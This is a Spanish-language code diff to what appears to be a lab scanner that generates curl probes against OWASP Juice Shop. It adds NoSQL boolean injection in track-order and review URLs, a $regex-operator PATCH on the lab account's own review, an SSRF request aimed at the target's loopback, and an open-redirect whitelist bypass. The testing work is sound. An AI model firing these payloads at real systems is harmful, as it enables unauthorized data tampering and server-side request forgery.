@@ -10,16 +10,19 @@ el detector: las sondas no llegaban a la evidencia.
   sesión de laboratorio y feedback con el captcha que la propia API
   devuelve (``GET /rest/captcha`` incluye la respuesta), y se lee el
   listado para confirmar persistencia sin codificar.
-- NoSQL: ``q[$ne]`` en búsqueda es SQL y ``/rest/products/reviews``
-  con operador modificaría todas las reseñas (no se hace). La vía
-  clásica de lectura es ``/rest/track-order/<id>`` con inyección
-  booleana ``' || true || '`` frente a un control inexistente:
-  diferencial de nº de pedidos, evidencia redactada a conteos.
-- SSRF: ``/profile/image/url`` exige sesión (cookie ``token``).
-  Registro de usuario de laboratorio → login → ``imageUrl`` al
-  ``robots.txt`` del loopback del propio blanco → lectura del archivo
-  subido (el servidor guarda el cuerpo descargado como imagen
-  pública) → control inexistente del mismo loopback.
+- NoSQL: la corrida 13 probó que track-order no diferencia en el
+  contenedor (control e inyección devuelven 1: Juice Shop sanea el
+  id en entorno contenedor y rellena ``data[0]={orderId:id}`` si no
+  hay pedidos). Fase 10.3: operador ``$regex`` anclado al ``_id`` de
+  la reseña propia de laboratorio en ``PATCH /rest/products/reviews``
+  frente a control inexistente (modifica solo la reseña propia,
+  nunca todas), más lectura diferencial de reseñas y track-order
+  contando solo pedidos reales (sin el placeholder).
+- SSRF: ``/profile/image/url`` exige sesión y el campo como
+  formulario (``application/x-www-form-urlencoded``/multipart, vía
+  multer); con JSON el campo no llega, responde 302 a /profile sin
+  descargar nada (corrida 13). Fase 10.3 envía ``imageUrl`` como
+  formulario al loopback del propio blanco y lee el archivo subido.
 - Open redirect: la lista blanca se comprueba por subcadena, así que
   un destino marcador ``.invalid`` que lleve la URL permitida como
   parámetro/fragmento/ruta la supera. ``curl`` no sigue la
@@ -162,6 +165,14 @@ def acciones_sin_sesion(base: str) -> list[list[str]]:
         _curl(f"{base}/rest/track-order/"
               "%27%20%7C%7C%20true%20%7C%7C%20%27"),
         _curl(f"{base}/rest/track-order/%27%7C%7Ctrue%7C%7C%27"),
+        # Fase 10.3: lectura diferencial de reseñas ($where
+        # this.product == id). Control producto inexistente frente
+        # a inyección booleana; en contenedor el id se sanea a
+        # número y no diferencia: lo dice el diagnóstico, y la
+        # prueba que sí diferencia es el operador sobre la reseña
+        # propia (acciones_nosql_operador).
+        _curl(f"{base}/rest/products/999999/reviews"),
+        _curl(f"{base}/rest/products/999999%7C%7Ctrue/reviews"),
         # Open redirect: bypass de lista blanca hacia .invalid.
         _curl(f"{base}/redirect?to={DESTINO_MARCADOR}"
               f"?pwned={URL_LISTA_BLANCA}"),
@@ -220,9 +231,12 @@ def acciones_autenticadas(base: str, token: str,
     # caer en el fallback SPA y no traer User-agent (causa probable
     # de que la Fase 10 no disparara en la corrida real).
     def _image_url(url_interna: str) -> list[str]:
+        # Fase 10.3: formulario, no JSON. La ruta lee el campo vía
+        # multer/urlencoded; con JSON imageUrl no llega y responde
+        # 302 a /profile sin descargar (corrida 13, marcador False).
         return _curl(f"{base}/profile/image/url", "-X", "POST",
-                     "-H", "Content-Type: application/json", *auth,
-                     "-d", json.dumps({"imageUrl": url_interna}))
+                     *auth, "--data-urlencode",
+                     f"imageUrl={url_interna}")
 
     def _leer_subida() -> list[str] | None:
         if usuario_id is None:
@@ -244,3 +258,61 @@ def acciones_autenticadas(base: str, token: str,
     if (lectura := _leer_subida()) is not None:
         acciones.append(lectura)
     return acciones
+
+
+def extraer_id_resena_lab(salida: str) -> str | None:
+    """_id de la reseña propia de laboratorio en el listado, o None.
+
+    Se busca el objeto cuyo autor es la cuenta de laboratorio o cuyo
+    mensaje lleva el marcador; nunca se usa un _id ajeno.
+    """
+    texto = salida or ""
+    cuerpo = texto.split("\n\n", 1)[-1]
+    try:
+        datos = json.loads(cuerpo)
+    except (json.JSONDecodeError, TypeError):
+        datos = None
+    if isinstance(datos, dict) and isinstance(datos.get("data"), list):
+        for resena in datos["data"]:
+            if isinstance(resena, dict) and resena.get("_id") and (
+                    resena.get("author") == EMAIL_LAB
+                    or "optimus-xss-7f3a" in str(
+                        resena.get("message", ""))):
+                return str(resena["_id"])
+        return None
+    # JSON truncado: ventana acotada al siguiente objeto.
+    for m in re.finditer(r'"_id"\s*:\s*"([^"]+)"', texto):
+        resto = texto[m.end():]
+        corte = resto.find('"_id"')
+        ventana = resto[:corte if corte >= 0 else 600]
+        if EMAIL_LAB in ventana or "optimus-xss-7f3a" in ventana:
+            return m.group(1)
+    return None
+
+
+def acciones_nosql_operador(base: str, token: str,
+                            resena_id: str) -> list[list[str]]:
+    """Fase 10.3: operador NoSQL acotado a la reseña propia.
+
+    Control: PATCH con id escalar inexistente (0 modificados).
+    Operador: PATCH con id {"$regex": "^<id propio>$"} — si el
+    servidor evalúa el operador en el filtro de documentos modifica
+    exactamente la reseña propia (1); si lo tratara como literal o
+    lo rechazara por tipo, modificaría 0. Nunca $ne sin anclar: eso
+    tocaría todas las reseñas y no se hace.
+    """
+    auth = ["-H", f"Authorization: Bearer {token}",
+            "-H", f"Cookie: token={token}"]
+    patron = "^" + re.escape(resena_id) + "$"
+    return [
+        _curl(f"{base}/rest/products/reviews", "-X", "PATCH",
+              "-H", "Content-Type: application/json", *auth,
+              "-d", json.dumps({
+                  "id": "optimus-inexistente-7f3a",
+                  "message": "optimus-lab control nosql"})),
+        _curl(f"{base}/rest/products/reviews", "-X", "PATCH",
+              "-H", "Content-Type: application/json", *auth,
+              "-d", json.dumps({
+                  "id": {"$regex": patron},
+                  "message": f"{MARCADOR_XSS} optimus-lab nosql"})),
+    ]
